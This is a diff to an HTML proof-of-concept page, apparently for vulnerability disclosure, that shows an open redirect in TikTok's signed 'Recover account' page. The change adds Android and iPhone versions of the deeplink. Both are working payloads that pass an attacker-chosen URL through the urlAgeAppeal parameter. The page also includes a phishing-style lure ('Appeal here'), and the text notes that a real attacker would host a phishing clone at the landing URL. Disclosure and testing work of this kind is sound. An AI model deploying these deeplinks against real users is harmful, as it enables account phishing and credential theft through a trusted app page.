@@ -23,19 +23,24 @@
     <h1>Open-redirect PoC</h1>
     <p>Demonstrates that TikTok's signed "Recover account" Lynx page opens an attacker-supplied URL via <code>app.openBrowser</code> with no host check.</p>
     <p class="lure">Do you want to recover your TikTok account?</p>
-    <a class="go" id="go" href="#">Appeal here →</a>
-    <p class="note">On tap: launches <code>tiktok://lynxview</code> → the real signed Recover-account page → "Verify now" opens the external browser on this PoC's benign landing page (where a real attacker would place a phishing clone).</p>
-    <p class="note">Deeplink fired: <code id="dl"></code></p>
+    <a class="go" id="goAndroid" href="#">Appeal here (Android) →</a><br>
+    <a class="go" id="goIphone" href="#">Appeal here (iPhone) →</a>
+    <p class="note">On tap: launches the TikTok deeplink → the real signed Recover-account page → "Verify now" opens the browser on this PoC's benign landing page (where a real attacker would place a phishing clone).</p>
+    <p class="note">Android payload: <code id="dlA"></code></p>
+    <p class="note">iPhone payload: <code id="dlI"></code></p>
   </div>
 </div>
 <script>
   var base = location.href.replace(/[^/]*$/, '');
   var redir = base + 'landed.html';
-  var dl = 'tiktok://lynxview?channel=fe_kids_mode_lynx&bundle=kids-age-appeal/template.js'
-         + '&dynamic=1&use_spark=1&urlAgeAppeal=' + encodeURIComponent(redir);
-  var a = document.getElementById('go');
-  a.href = dl;
-  document.getElementById('dl').textContent = dl;
+  var query = '://lynxview?channel=fe_kids_mode_lynx&bundle=kids-age-appeal/template.js'
+            + '&dynamic=1&use_spark=1&urlAgeAppeal=' + encodeURIComponent(redir);
+  var dlA = 'tiktok' + query;         // Android (proven)
+  var dlI = 'snssdk1233' + query;     // iPhone (TikTok iOS internal scheme)
+  var ga = document.getElementById('goAndroid'); ga.href = dlA;
+  var gi = document.getElementById('goIphone'); gi.href = dlI;
+  document.getElementById('dlA').textContent = dlA;
+  document.getElementById('dlI').textContent = dlI;
 </script>
 </body>
 </html>
